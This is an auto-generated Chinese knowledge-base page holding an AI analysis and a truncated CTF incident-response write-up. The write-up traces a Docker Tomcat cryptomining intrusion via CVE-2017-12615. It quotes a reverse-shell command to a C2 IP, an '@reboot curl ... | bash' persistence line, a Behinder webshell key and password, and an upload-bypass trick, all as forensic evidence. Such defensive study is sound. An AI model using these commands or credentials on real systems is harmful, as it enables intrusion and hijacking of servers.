@@ -1,0 +1,343 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>应急响应-Docker Tomcat 挖矿入侵溯源 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>应急响应-Docker Tomcat 挖矿入侵溯源</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-02-11
+ · 作者：juancake · <a href="https://xz.aliyun.com/news/91613" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">CTF</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：主机威胁检测、防御规避、恶意进程检测、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：本文是一篇应急响应/入侵溯源类技术文章（CTF 实战复盘），场景为某公司运维人员发现 Docker 容器中运行的 Tomcat 服务器 CPU 占用率异常飙升，怀疑被植入挖矿程序。作者以安全应急响应人员身份对容器进行全流程取证分析，涵盖漏洞利用、Webshell 排查、C2 定位、挖矿程序发现、持久化机制分析及内存取证，属于典型的主机安全威胁检测与事件响应案例。
+
+- 时间线（攻击链还原）：
+1. 攻击者利用 CVE-2017-12615（Tomcat PUT 方法任意文件上传漏洞，因 web.xml 中 DefaultServlet 的 readonly 参数被设为 false）上传 JSP Webshell；
+2. 在 webapps/ROOT/ 目录植入多个 Webshell，其中包括冰蝎（Behinder）马（AES 密钥 3c6e0b8a9c15224a，连接密码 pass）；
+3. 通过 shell.jsp（358 字节单句马）建立反向 Shell，连接 C2 服务器 193.239.86.139:8888；
+4. 从 www.atteppzkf.com:8443 下载 exec.sh 脚本，投放挖矿二进制至隐藏目录 /opt/.kthread/kthread 与 /opt/.X11-Xtrace/kworker；
+5. 通过 crontab 写入 @reboot 定时任务实现重启持久化；
+6. 挖矿程序 kworker 运行后连接矿池 159.198.35.43:8081（反向 DNS 解析域名 nc-ph-0601-10.web-hosting.com）；
+7. 挖矿程序（Go 语言编写）通过 msgpack 序列化收集主机信息（elevated、encrypt_key、host、ipaddr、os_version、process、type、user 等字段）并回传。
+
+- 攻击原理：
+1. CVE-2017-12615：Tomcat DefaultServlet 的 readonly 默认为 true，被显式改为 false 后允许 HTTP PUT 上传文件，攻击者通过文件名后追加 ::$DATA 或 / 绕过后缀校验，上传 JSP 木马实现 RCE；
+2. 冰蝎 Webshell：服务端内置 16 字节 AES 密钥，流量加密以规避传统特征检测；
+3. 反向 Shell：sh -i &gt;&amp; /dev/tcp/193.239.86.139/8888 0&gt;&amp;1 将容器 Shell 重定向至攻击者服务器；
+4. 持久化：@reboot curl https://... | bash，每次重启从远程拉取脚本直接管道执行（脚本本体不落盘，兼具无文件执行与 LotL 特征）；
+5. 恶意样本：Go 编写的 ELF 二进制，采用 UPX 变体（UUU）加壳，010 无标准 UPX 特征字段，增加脱壳与分析难度。
+
+- 攻击详情（检测与溯源方法）：
+1. 进程排查：docker exec + top 查看容器内进程资源占用；
+2. 配置审计：grep web.xml 中 readonly 参数定位漏洞入口；
+3. Webshell 识别：利用冰蝎 JSP 服务端典型体积（约 2600 字节）筛选可疑文件，cat 提取 AES 密钥与密码；
+4. 网络排查：ss -ant 检查 ESTABLISHED 长连接定位 C2 与矿池；
+5. 挖矿程序定位：crontab -l 发现持久化任务，find / -type f -executable -mtime -200 排除系统路径后锁定隐藏目录中的可疑二进制；
+6. 动态验证：运行 kworker 并通过 ss -antp 观察其主动外连矿池行为；
+7. 静态分析：file 确认 ELF、DIE 识别加壳、IDA strings 发现 UUU 加壳标识；
+8. 内存取证：gdb dump 挖矿程序堆内存，strings + 正则提取 msgpack 字段名还原信息收集行为。
+
+- 攻击特征（IOC 与 TTPs 汇总）：
+1. 隐藏目录：/opt/.kthread、/opt/.X11-Xtrace（以点开头躲避常规 ls）；
+2. 进程伪装：恶意程序命名为 kthread、kworker 冒充 Linux 内核线程，迷惑 top/ps 排查；
+3. 加壳对抗：UPX 变体（UUU）加壳阻碍静态分析与脱壳；
+4. 痕迹清理：/tmp、/var/tmp、/dev/shm 常规落盘路径被清理；
+5. 持久化：@reboot curl | bash 定时任务，脚本不落盘；
+6. IOC：C2 193.239.86.139:8888、矿池 159.198.35.43:8081（nc-ph-0601-10.web-hosting.com）、脚本托管域名 www.atteppzkf.com:8443、冰蝎密钥 3c6e0b8a9c15224a。
+
+该文章虽以 CTF 题解形式呈现，但内容实质为完整的主机入侵应急响应与威胁检测流程，重点涉及恶意进程检测（伪装内核线程的挖矿程序）、持久化机制分析（crontab @reboot）与防御规避手段（隐藏目录、进程伪装、加壳、痕迹清理），与主机安全类标签高度匹配；文中不涉及信令安全、移动通信安全、后量子密码及 AI 安全内容。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:09:18</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">Docker Tomcat 挖矿入侵溯源
+某公司运维人员发现其Docker容器中运行的Tomcat服务器CPU占用率异常飙升，怀疑服务器被入侵并植入了挖矿程序。现需要你作为安全应急响应人员，对该服务器进行全面的安全分析和溯源。
+注意：请勿删除任何感染样本，仅进行溯源分析！这是真实程序！！
+命令：cat yingji-v1.tar | docker load
+Q1：攻击者利用了什么漏洞入侵了Tomcat服务器？请给出漏洞编号。
+提交方式：QHCTF{CVE-XXXX-XXXXX}
+先加载docker镜像获取镜像名称
+docker load &lt; yingji-v1.tar
+加载成功后，运行容器
+docker run -d --name tomcat_analysis yingji:v1
+首先看看这个“飙升”的 CPU 是哪个进程导致的：
+docker exec -it tomcat_analysis top -n 1 -b
+#显示容器的进程和资源使用情况
+从
+top
+的输出结果来看，目前并没有看到 CPU 飙升的异常进程**（只有 Tomcat 自身的
+java
+进程和
+top
+进程）
+搜一下常见的Tomcat漏洞，找到
+CVE-2017-12615
+我们审计一下
+配置与静态文件
+，检查是否有人故意关闭了只读限制
+docker exec -it tomcat_analysis grep -C 5 &#34;readonly&#34; /usr/local/tomcat/conf/web.xml
+#在 Tomcat 容器的 web.xml 配置文件中搜索 &#34;readonly&#34; 这个关键词，并显示每个匹配行及其前后各 5 行内容
+&lt;init-param&gt;&lt;param-name&gt;readonly&lt;/param-name&gt;&lt;param-value&gt;false&lt;/param-value&gt;&lt;/init-param&gt;
+在 Tomcat 的
+DefaultServlet
+配置中，
+readonly
+参数默认应该是
+true
+。当它被显式设置为
+false
+时，Tomcat 会允许客户端通过
+HTTP PUT
+方法上传文件到服务器。
+攻击者利用这个配置，通过精心构造的请求（例如在文件名后加上
+::$DATA
+或
+/
+）绕过后缀检查，直接上传 JSP 木马（Webshell），从而实现远程代码执行（RCE）。
+这个漏洞的编号是：
+CVE-2017-12615
+flag1：QHCTF{CVE-2017-12615}
+Q2:其中一个Webshell是冰蝎(Behinder)马，请找出其连接密钥和密码。
+提交方式：QHCTF{密钥_密码}
+攻击者上传的文件一般在
+webapps/ROOT/
+目录下
+docker exec -it tomcat_analysis ls -l /usr/local/tomcat/webapps/ROOT/
+在冰蝎（Behinder）的 Webshell 家族中，文件的
+大小
+是一个非常重要的线索。
+冰蝎 v2.0/v3.0
+的 JSP 服务端代码通常在
+2600 字节
+左右。
+在列表中，有几个文件大小非常接近（
+2615-2620 字节
+）：
+I6lPn7.jsp
+(2620)
+hMS8xu.jsp
+(2620)
+jj.jsp
+(2615)
+jjj.jsp
+(2615)
+faiz.jsp
+(2616)
+zj.jsp
+(2617)
+docker exec -it tomcat_analysis cat /usr/local/tomcat/webapps/ROOT/faiz.jsp
+String xc=&#34;3c6e0b8a9c15224a&#34;;
+这就是冰蝎用于 AES 加密的
+16位密钥
+。代码中紧接着定义了：
+String pass=&#34;pass&#34;;
+这里的
+pass
+变量就是连接时填写的
+密码
+。
+QHCTF{3c6e0b8a9c15224a_pass}
+Q3:攻击者使用反向Shell连接到了哪个C2服务器？请给出IP和端口。
+提交方式：{IP:端口}
+要找到反向 Shell 的 C2（控制端）地址，我们需要从容器的
+网络连接
+、
+历史命令
+或
+残留的攻击脚本
+入手。反向 Shell 通常会在系统后台留下长连接。
+#docker exec -it tomcat_analysis netstat -anpt
+docker exec -it tomcat_analysis ss -ant
+#显示所有 TCP socket 的简要信息
+容器内目前的网络状态只有 Tomcat 默认的监听端口（8005, 8009, 8080），没有发现正在连接的
+ESTABLISHED
+状态的长连接。这说明反向 Shell 现在
+没有运行
+。
+再返回刚刚的木马列表，注意这个shell.jsp还有rce.jsp，大小为
+358 字节
+的文件，种大小的文件通常是简单的“单句马”或“反弹 Shell 脚本”。
+docker exec -it tomcat_analysis cat /usr/local/tomcat/webapps/ROOT/shell.jsp
+脚本通过执行以下系统命令，将容器的 Shell 环境重定向到攻击者的服务器：
+sh -i &gt;&amp; /dev/tcp/193.239.86.139/8888 0&gt;&amp;1
+QHCTF{193.239.86.139:8888}
+Q4:攻击者在服务器上植入了挖矿程序，请找出挖矿程序的完整路径（有多个请用逗号分隔）
+提交方式：QHCTF{路径1,路径2}
+要找到挖矿程序的路径，我们需要寻找那些在后台运行、具有高 CPU 消耗特征或被计划任务调用的二进制文件。
+在 Docker 容器应急中，挖矿程序通常会隐藏在
+/tmp
+、
+/var/tmp
+或
+/dev/shm
+等具有写权限的目录中，有时也会伪装成系统服务。
+挖矿程序为了持久化，通常会写入
+crontab
+crontab
+：Linux 定时任务管理工具
+docker exec -it tomcat_analysis crontab -l
+#列出 Tomcat 容器内当前用户的所有定时任务配置。
+通过命令
+crontab -l
+看到的：
+@reboot curl https://www.atteppzkf.com:8443/d/opi1G30i/exec.sh | bash
+这说明服务器每次启动都会从远程下载一个
+exec.sh
+脚本并执行。
+挖矿程序通常是由这类脚本下载并安装到本地特定目录的。
+既然脚本执行了，它一定会在本地存放二进制文件。
+docker exec -it tomcat_analysis ls -la /tmp /var/tmp /dev/shm
+#同时查看/tmp /var/tmp /dev/shm三个不同的临时目录的状态
+看来这些常规路径（
+/tmp
+等）已经被清理过。
+挖矿程序通常很大，而且是二进制格式。我们查找最近 200 天内修改过、且
+不在标准系统路径下
+的二进制文件：
+docker exec -it tomcat_analysis find / -type f -executable -mtime -200 2&gt;/
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
